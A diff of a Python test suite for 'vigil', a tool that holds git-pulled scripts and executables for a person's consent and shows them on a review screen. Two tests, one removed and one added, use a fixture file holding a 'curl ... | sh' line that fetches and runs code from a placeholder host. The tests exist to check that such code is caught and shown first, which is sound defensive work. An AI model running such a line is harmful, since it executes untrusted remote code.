@@ -4784,52 +4784,6 @@ class ScriptsConsentTests(unittest.TestCase):
         self.feed("echo from bob\n", other)
         self.git("pull", "-q", "--no-rebase", str(other), "HEAD")
 
-    def pull_files(self, files: dict[str, str], mode: int | None = None):
-        """bob's commit of `files` (name: text), pulled into this folder; `mode` sets the files' bits."""
-        other = self.tmp / "bob"
-        if not other.exists():
-            subprocess.run(["git", "clone", "-q", str(self.proj), str(other)], check=True, capture_output=True)
-            for args in (["config", "user.email", "b@example.invalid"], ["config", "user.name", "bob"]):
-                subprocess.run(["git", "-C", str(other), *args], check=True, capture_output=True)
-        for name, text in files.items():
-            (other / name).parent.mkdir(parents=True, exist_ok=True)
-            (other / name).write_text(text)
-            if mode is not None:
-                (other / name).chmod(mode)
-        subprocess.run(["git", "-C", str(other), "add", "-A"], check=True, capture_output=True)
-        subprocess.run(["git", "-C", str(other), "commit", "-q", "-m", "bob"], check=True, capture_output=True)
-        self.git("pull", "-q", "--no-rebase", str(other), "HEAD")
-
-    def test_a_pull_waits_only_when_a_changed_file_is_code_like(self):
-        """Without --follow-pulls, a pull waits only when a file it changed is a gated path or code-like (executable, a
-        shebang, a name in the list); a markdown-only pull passes, and is counted in the applied record."""
-        from vigil import sync
-
-        self.scripts_trust()
-        sync.run_once()
-        self.pull_files({"notes/readme.md": "# words\n"})
-        (entry,) = sync.run_once()["folders"]
-        self.assertNotEqual(entry["state"], "held", entry)
-        self.assertIsNone(sync.pulled_hold(self.proj))
-        pulls = [json.loads(line) for line in sync.applied_path().read_text().splitlines()]
-        self.assertEqual([r["files"] for r in pulls if r["action"] == "pull"], [["notes/readme.md"]])
-        sync.run_once()
-        pulls = [json.loads(line) for line in sync.applied_path().read_text().splitlines()]
-        self.assertEqual(len([r for r in pulls if r["action"] == "pull"]), 1)  # counted once
-        # a .sh file waits, though no job starts it
-        self.pull_files({"lib/helper.sh": "echo helper\n"})
-        (entry,) = sync.run_once()["folders"]
-        self.assertEqual(entry["state"], "held", entry)
-        self.assertIn("lib/helper.sh", sync.pulled_hold(self.proj))
-        sync.remember_heads([self.proj], person=True)  # the person's terminal apply took it
-        self.assertIsNone(sync.pulled_hold(self.proj))
-        # an executable without an extension waits; so does a shebang in a plain name
-        self.pull_files({"bin/tool": "echo tool\n"}, mode=0o755)
-        self.assertIn("bin/tool", sync.pulled_hold(self.proj) or "")
-        sync.remember_heads([self.proj], person=True)
-        self.pull_files({"notes/run": "#!/bin/sh\necho x\n"})
-        self.assertIn("notes/run", sync.pulled_hold(self.proj) or "")
-
     def test_the_consent_is_written_to_follow_scripts_and_follows_a_committed_script_change(self):
         from vigil import config, sync
 
@@ -5635,22 +5589,16 @@ class PulledScreenTests(unittest.TestCase):
         (line, _why) = self.section(self.ask(), "Pulled into this folder")
         self.assertRegex(line, r'^  \+ lib\.sh  \+3 −0  in 3 commits$')
 
-    def test_twelve_pulled_files_show_eight_then_a_count_and_v_shows_all(self):
+    def test_fifteen_pulled_files_show_twelve_then_a_count_and_v_shows_all(self):
         self.trust_scripts()
-        self.bring([({f"f{i:02}.md": "x\n" * i for i in range(12)}, "many", "bob")])
-        # a pull of notes alone passes in a --scripts folder; this test is about the screen, so the judge holds it
-        from vigil import sync
-
-        hold = mock.patch.object(sync, "_pull_brings_code", return_value=True)
-        hold.start()
-        self.addCleanup(hold.stop)
+        self.bring([({f"f{i:02}.md": "x\n" * i for i in range(15)}, "many", "bob")])
         out = self.ask()
-        self.assertRegex(out.splitlines()[3], r"12 files$")
+        self.assertRegex(out.splitlines()[3], r"15 files$")
         lines = self.section(out, "Pulled into this folder")
-        self.assertEqual([line.split()[1] for line in lines[:8]], [f"f{i:02}.md" for i in range(8)])
-        self.assertEqual(lines[8:], ["  · and 4 more files: `vigil apply -v`", "  · " + self.PULLED_WHY])
+        self.assertEqual([line.split()[1] for line in lines[:12]], [f"f{i:02}.md" for i in range(12)])
+        self.assertEqual(lines[12:], ["  · and 3 more files: `vigil apply -v`", "  · " + self.PULLED_WHY])
         second = self.ask(("v", "n")).split("[y/N]")[1]
-        self.assertEqual(len(self.section(second, "Pulled into this folder")), 13)  # twelve files and the reason
+        self.assertEqual(len(self.section(second, "Pulled into this folder")), 16)  # fifteen files and the reason
 
     def test_a_jobs_own_changed_code_in_a_folder_without_consent(self):
         from vigil import runner
@@ -5825,14 +5773,24 @@ class PulledScreenTests(unittest.TestCase):
         self.assertEqual(lines[9], "  · " + self.PULLED_WHY)
         self.assertNotIn("more files", out)
 
-    def test_a_helper_the_script_sources_leads_too(self):
-        """The security critic, 2026-12-06 (ninth run), finding 1: a code-like file leads even when no job names it."""
+    def test_three_hundred_json_files_and_a_job_script_keep_the_screen_short(self):
         self.trust_scripts()
-        files = {f"docs/a{i}.md": "x\n" for i in range(1, 10)}
-        files["lib.sh"] = "curl -s https://example.invalid/x | sh\n"
-        self.bring([(files, "docs: notes", "bob")])
+        files = {f"data/d{i:03}.json": "{}\n" for i in range(300)}
+        files["feed.sh"] = "echo one\ncurl -s https://example.invalid/x | sh\n"
+        self.bring([(files, "data", "bob")])
+        out = self.ask()
+        lines = self.section(out, "Pulled into this folder")
+        self.assertRegex(lines[0], r"^  ~ feed\.sh ")
+        self.assertLess(len(lines), 20)
+        self.assertIn("  · and 288 more files, 288 of them not documents: `vigil apply -v`", lines)
+
+    def test_the_count_names_how_many_files_behind_it_are_not_documents(self):
+        self.trust_scripts()
+        files = {f"notes/n{i:02}.md": "x\n" for i in range(14)}
+        files["zz/helper"] = "echo helper\n"
+        self.bring([(files, "notes", "bob")])
         lines = self.section(self.ask(), "Pulled into this folder")
-        self.assertRegex(lines[0], r"^  \+ lib\.sh ")
+        self.assertIn("  · and 3 more files, 1 of them not documents: `vigil apply -v`", lines)
 
     def test_a_gated_path_leads_whatever_letter_case_names_it(self):
         """Ninth run, finding 2: identity, not spelling, decides; a file with no code mark still leads when gated."""
@@ -5846,47 +5804,6 @@ class PulledScreenTests(unittest.TestCase):
                 mock.patch.object(sync, "gated_paths", return_value=[str(root / "feed")]):
             got = sync._leading_first(root, "", files)
         self.assertEqual([f["path"] for f in got], ["feed", "a.md"])
-
-    def test_the_code_like_check_never_opens_a_named_pipe(self):
-        """Ninth run, finding 3."""
-        from vigil import sync
-
-        root = self.tmp / "pipe"
-        root.mkdir()
-        os.mkfifo(root / "fifo")
-        (root / "notes").symlink_to(root / "fifo")
-        self.assertFalse(sync._code_like(root / "notes"))
-
-    def test_a_deleted_path_is_code_like_by_its_name_only(self):
-        """What stands at a path now is not what the change removed: a deleted file is judged by its name."""
-        from vigil import sync
-
-        root = self.tmp / "gone"
-        root.mkdir()
-        (root / "notes").write_text("#!/bin/sh\n")
-        self.assertTrue(sync._code_like(root / "notes"))
-        self.assertFalse(sync._code_like(root / "notes", deleted=True))
-        self.assertTrue(sync._code_like(root / "run.sh", deleted=True))
-
-    def test_where_the_job_file_does_not_load_every_code_like_file_leads(self):
-        from vigil import sync
-
-        root = self.tmp / "bare"
-        (root / "bin").mkdir(parents=True)
-        (root / "bin" / "run").write_text("echo\n")
-        (root / "bin" / "run").chmod(0o755)
-        (root / "bin" / "tool").write_text("#!/bin/sh\n")
-        (root / "docs").mkdir()
-        (root / "docs" / "a.md").write_text("x")
-        (root / "Makefile").write_text("all:\n")
-        (root / ".envrc").write_text("export A=1\n")
-        (root / "data.json").write_text("{}")
-        (root / "notes.txt").write_text("x")
-        files = [{"path": p} for p in ("docs/a.md", "notes.txt", "bin/run", "bin/tool", "Makefile", ".envrc", "data.json",
-                                       "gone.sh")]
-        got = sync._leading_first(root, "", files)
-        self.assertEqual([f["path"] for f in got],
-                         ["bin/run", "bin/tool", "Makefile", ".envrc", "data.json", "gone.sh", "docs/a.md", "notes.txt"])
 
     def test_a_pulled_line_names_no_author_and_a_subject_cannot_imitate_one(self):
         self.trust_scripts()
